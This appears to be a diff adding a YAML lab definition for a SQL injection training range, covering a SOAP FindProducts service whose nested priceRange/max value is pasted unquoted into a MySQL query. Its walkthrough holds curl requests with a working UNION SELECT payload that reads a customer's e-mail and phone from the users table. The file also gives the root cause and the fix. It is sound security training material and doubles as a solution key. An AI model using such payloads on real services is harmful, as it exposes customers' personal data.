@@ -1,0 +1,101 @@
+# SOAP-05 — Price-range criteria
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}.
+id: SOAP-05
+order: 37
+title: Price-range criteria
+category: soap-api
+technique: union
+api: soap
+difficulty: Intermediate
+engine: mysql
+optional: false
+cwe:
+- CWE-89
+summary: The injectable value sits two levels deep in a complex type from the WSDL schema.
+scenario: 'FindProducts takes a <code>criteria</code> complex type: an optional category and a <code>priceRange</code> with
+  <code>min</code> and <code>max</code>. The schema says both prices are <code>xs:decimal</code>; the service checks the
+  category and <code>min</code>, and pastes <code>max</code> into the query unquoted.'
+objective: Read the e-mail address and phone number of the customer Dana Whitfield through the InventoryService.
+application:
+  feature: soap.inventory.find_products
+  feature_name: Supplier SOAP InventoryService FindProducts
+  route: POST /soap/InventoryService (FindProducts)
+  parameter: criteria/priceRange/max (SOAP complex type)
+  query_context: Unquoted number in WHERE … AND p.price <= … ORDER BY p.price LIMIT 50; 4 columns
+  verbose_errors: false
+  entry_point: /soap/InventoryService
+completion:
+  validator: customer_record_rows
+  condition: The product search returned Dana Whitfield's e-mail address and phone number.
+  evidence: The cells of the product query's rows are checked for the target customer's contact details, which are randomised
+    on every reset.
+prerequisites:
+- curl, or Burp Suite with the traffic of the tab the Launch button opened.
+- UNI-05 helps.
+learning_objectives:
+- Build nested complex-type parameters from a WSDL schema.
+- 'Inject into a numeric value: no quote to close, then UNION.'
+accounts: []
+hints:
+- Find <code>tns:ProductCriteria</code> and <code>tns:PriceRange</code> in the WSDL's schema.
+- Try a letter in <code>min</code>, then in <code>max</code>. Only one of them is checked.
+- Four columns. MySQL's <code>CONCAT_WS()</code> fits two values into one.
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the service answers from the live store, not your lab.'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'The WSDL''s schema nests the criteria. A normal search:'
+    code: |-
+      curl -s -b "$C" "$SHOP/soap/InventoryService" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart:supplier:inventory:2024#FindProducts"' --data-binary @- <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/" xmlns:inv="urn:nexamart:supplier:inventory:2024">
+        <soap:Body><inv:FindProducts><inv:criteria><inv:category>audio</inv:category><inv:priceRange><inv:min>50</inv:min><inv:max>100</inv:max></inv:priceRange></inv:criteria></inv:FindProducts></soap:Body>
+      </soap:Envelope>
+      XML
+  - text: 'A letter in <code>min</code> gets a Client fault (checked); in <code>max</code> it gets a Server fault (it reached
+      the SQL):'
+    code: |-
+      curl -s -b "$C" "$SHOP/soap/InventoryService" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart:supplier:inventory:2024#FindProducts"' --data-binary @- <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/" xmlns:inv="urn:nexamart:supplier:inventory:2024">
+        <soap:Body><inv:FindProducts><inv:criteria><inv:priceRange><inv:min>0</inv:min><inv:max>100x</inv:max></inv:priceRange></inv:criteria></inv:FindProducts></soap:Body>
+      </soap:Envelope>
+      XML
+  - text: 'Append a UNION after the number. Four columns; put the e-mail and phone in the name column:'
+    code: |-
+      curl -s -b "$C" "$SHOP/soap/InventoryService" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart:supplier:inventory:2024#FindProducts"' --data-binary @- <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/" xmlns:inv="urn:nexamart:supplier:inventory:2024">
+        <soap:Body><inv:FindProducts><inv:criteria><inv:priceRange><inv:min>0</inv:min><inv:max>100 UNION SELECT NULL,CONCAT_WS(':',email,phone),NULL,NULL FROM users WHERE last_name='Whitfield'-- -</inv:max></inv:priceRange></inv:criteria></inv:FindProducts></soap:Body>
+      </soap:Envelope>
+      XML
+  - text: One product's <code>name</code> is Dana Whitfield's e-mail and phone. Solved.
+source_to_sink:
+- 'Source: criteria/priceRange/max (SOAP complex type) — sent to POST /soap/InventoryService (FindProducts).'
+- 'Feature: Supplier SOAP InventoryService FindProducts.'
+- While this lab runs in vulnerable mode the service dispatches to find_products() in vulnerable/api_soap.py; otherwise
+  the parameterised find_products() in repositories/api.py runs.
+- 'Sink: the value is concatenated into the SQL text (Unquoted number in WHERE … AND p.price <= …; 4 columns) and executed
+  by Database.raw() on MySQL 8, as this lab''s own least-privilege account.'
+- 'Observed: The product search returned Dana Whitfield''s e-mail address and phone number.'
+root_cause: The WSDL declares the price range as xs:decimal, but the service never validates messages against its schema,
+  and the query takes max as SQL text. A type in a schema is documentation until something enforces it.
+remediation: 'Parse both prices as decimals and bind them as driver parameters, as find_products() in repositories/api.py
+  does; validate messages against the schema. Defence in depth: a least-privilege database account per application, statement
+  timeouts and generic faults.'
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the MySQL 8 template, creates
+    a new least-privilege account and writes newly randomised secrets. The instance's generation number goes up, so any
+    shop session still bound to the old instance is signed out. Your progress record (solved before, hints, solution viewed)
+    is kept.
+code:
+  vulnerability: NXV-SOAP-05
+  vulnerable: nexamart.storefront.vulnerable.api_soap.find_products
+  secure: nexamart.storefront.repositories.api.find_products
+regression_test: tests/test_labs.py::x_soap05
